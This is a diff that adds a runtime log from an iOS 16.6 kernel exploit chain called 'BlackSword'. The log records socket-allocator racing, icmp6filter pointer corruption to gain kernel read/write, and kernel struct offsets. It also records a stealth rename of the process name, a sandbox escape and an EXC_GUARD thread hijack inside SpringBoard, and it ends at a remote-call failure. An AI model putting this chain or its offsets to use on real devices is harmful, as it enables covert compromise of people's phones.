@@ -1,0 +1,81 @@
+# BlackSword chain session 2026-12-09 21:53:57
+[21:53:57.113] [KRW] not ready: missing sockets control=-1 rw=-1
+[21:53:57.113] [ESP] Step 1: Running kernel exploit...
+[21:53:57.114] [offsets] applied 20G75 T8101 KC-verified profile
+[21:53:57.114] [ENV] iOS 16.6 (build 20G75, xnu 22.6.0) device=iPhone13,2 model=D53gAP
+[21:53:57.114] [ENV] engine: PAC=yes below17=yes A18+=no exploit=DarkSword (data-only, no PPL/PSC)
+[21:53:57.114] [ENV] offset band: iOS 16.0-16.7 + 20G75 T8101 profile
+[21:53:57.114] [ENV] proc: p_ucred=0x0 p_task=0x0 p_fd=0xd0 fd_ofiles=0x28 fd_cdir=0x48 task_map=0x28
+[21:53:57.114] [ENV] thread: t_tro=0x370 tro_proc=0x10 tro_task=0x20 ctid=0x418 kstackptr=0xf0 threads_next=0x360
+[21:53:57.114] [ENV] thread2: upcb=0xb0 ctxdata=0xa8 mutex=0x3a0 ast=0x340 guard=0x318 mach_exc=0x0
+[21:53:57.114] [ENV] label: cr_label=0x78 l_perpolicy_amfi=0x8 kalloc_view=0x10
+[21:53:57.114] [KRW] No cached state — running fresh exploit chain.
+[21:53:57.114] [+] Running on non-A18/M4 device
+[21:53:57.114] [KRW] Racing TCP socket zone allocator...
+[21:53:57.116] [+] readFd: 5
+[21:53:57.116] [+] writeFd: 6
+[21:53:57.116] [i] process marker guest='BlackSword' host='BlackSword' kernel='BlackSword'
+[21:53:57.116] [i] process_marker[0]=BlackSword
+[21:53:57.116] [i] totalSearchMappingPagesNum: 0x10000
+[21:53:57.116] [i] searchMappingSize: 0x8000000
+[21:53:57.116] [i] totalSearchMappingSize: 0x40000000
+[21:53:57.116] [i] searchMappingNum: 0x8
+[21:53:57.117] [+] physicalMappingAddress: 0x1170d8000
+[21:53:57.117] [+] pcObject: 41219
+[21:53:57.117] [+] pcAddress: 0xb83994000
+[21:53:57.126] [KRW] not ready: missing sockets control=-1 rw=-1
+[21:53:57.148] [KRW] not ready: missing sockets control=-1 rw=-1
+[21:53:57.678] [i] socketPortsCount: 22528
+[21:53:57.679] [i] startPcbId: 90156
+[21:53:57.679] [i] endPcbId: 135210
+[21:53:57.679] [i] looking in search mapping: 0
+[21:54:00.746] [+] matched PCB via process marker: BlackSword
+[21:54:00.746] [+] pcbStartOffset: 0
+[21:54:00.746] [+] targetInpGencnt: 0x1c380
+[21:54:00.746] [+] inpListNextPointer: 0xffffffe803630400
+[21:54:00.746] [+] icmp6Filter: 0xffffffeccc4b91c0
+[21:54:00.746] [KRW] restore snapshot saved controlFilter=0xffffffeccc4b91c0 rwFilter=0xffffffeccc4b9180
+[21:54:00.746] [+] Corrupting icmp6filter pointer...
+[21:54:00.762] [+] target corrupted: 0xffffffe803630550
+[21:54:00.762] [+] Found control_socket at idx: 12714
+[21:54:00.843] [+] pe_v1: post-acquire cleanup complete
+[21:54:00.843] [+] highestSuccessIdx: 498
+[21:54:00.843] [+] successReadCount: 272
+[21:54:00.855] [OK] Kernel memory r/w acquired.
+[21:54:00.855] [stealth] p_comm BlackSword -> nsftr (proc=0xffffffe801ed2298 off=0x579)
+[21:54:00.855] [stealth] early p_comm rename at krw-ready (fix24a)
+[21:54:00.855] [+] controlSocketPcb: 0xffffffe803630000
+[21:54:00.855] [+] proto walk[0]: socket=0xffffffe8036c6290 proto=0xfffffff01041fcc0
+[21:54:00.855] [+] searching for kernel Mach-O header from 0xfffffff00e08c000...
+[21:54:00.857] [+] candidate Mach-O at 0xfffffff00d04c000: filetype=11 cpuinfo=0xbc0000002 iter=1040
+[21:54:00.857] [+] candidate Mach-O at 0xfffffff00cf90000: filetype=2 cpuinfo=0x2c0000002 iter=1087
+[21:54:00.857] [+] candidate Mach-O at 0xfffffff00cf88000: filetype=12 cpuinfo=0xc00000002 iter=1089
+[21:54:00.857] [+] found MH_FILESET header at 0xfffffff00cf88000
+[21:54:00.857] [+] kernel_base:  0xfffffff00cf88000
+[21:54:00.857] [+] kernel_slide: 0x5f84000
+[21:54:00.857] [OK] Kernel mapped at 0xfffffff00cf88000 (slide +0x5f84000).
+[21:54:00.857] early_kread64(0xfffffff00cf88000) -> 0x100000cfeedfacf
+[21:54:00.857] win??
+[21:54:01.863] [ESP] Kernel r/w established, slide=0x5f84000
+[21:54:01.952] [kc] direct copy succeeded (sandbox-free)
+[21:54:02.011] Starting XPF with /var/mobile/Documents/kc (Darwin Kernel Version 22.6.0: Wed Jun 28 20:50:15 PDT 2023; root:xnu-8796.142.1~1/RELEASE_ARM64_T8101)
+[21:54:02.011] Kernel base: 0xfffffff007004000
+[21:54:02.011] Kernel entry: 0xfffffff007d7c540
+[21:54:02.041] [xpf] allproc offset from base: 0x34ff670
+[21:54:02.049] [xpf] t1sz_boot: 0x19
+[21:54:02.049] XPF finished in 0.038773 seconds
+[21:54:02.050] [ESP] Sandbox already escaped
+[21:54:02.050] [ESP] Step 3: Opening SpringBoard channel...
+[21:54:02.052] [RemoteCall] Found SpringBoard in kernel (pid=33) — preparing EXC_GUARD thread hijack.
+[21:54:02.052] [rc16] helper staged target=0xffffffeab3148dc8 dummy mutex fake=0x10000000 original=0
+[21:54:02.260] [rc16] iter 0 stack tro replace count=1 base=0xffffffe4bc618000
+[21:54:02.364] [rc16] verify exc-actions after-stack-swap: thread=0xffffffeab3148dc8 tro=0xffffffe7b30ac220 actions=0xffffffeab4051200 port=0x14a7e76b9833bc10 expected=0xffffffeb9833bc10 dummy=0 behavior=0x80000002 flavor=0x6 ok=1
+[21:54:02.364] [rc16] helper cleanup kstack=0 success=1
+[21:54:02.365] [rc16] helper staged target=0xffffffeab62a5b38 dummy mutex fake=0x10000000 original=0
+[21:54:02.571] [rc16] iter 0 stack tro replace count=1 base=0xffffffe4bc228000
+[21:54:02.676] [rc16] verify exc-actions after-stack-swap: thread=0xffffffeab62a5b38 tro=0xffffffe7b30b0e20 actions=0xffffffeab4051c00 port=0xd699f6eb9833bc10 expected=0xffffffeb9833bc10 dummy=0 behavior=0x80000002 flavor=0x6 ok=1
+[21:54:02.676] [rc16] helper cleanup kstack=0 success=1
+[21:54:02.676] [RemoteCall] EXC_GUARD injected on 2 thread(s) — waiting for trap.
+[21:54:02.676] [RemoteCall] Thread trapped — hijacking execution inside SpringBoard.
+[21:54:04.190] [do_remote_call_temp_internal:1187] getpid failed
+[21:54:04.190] [init_remote_call:2062] bootstrap getpid failed before synthetic thread creation
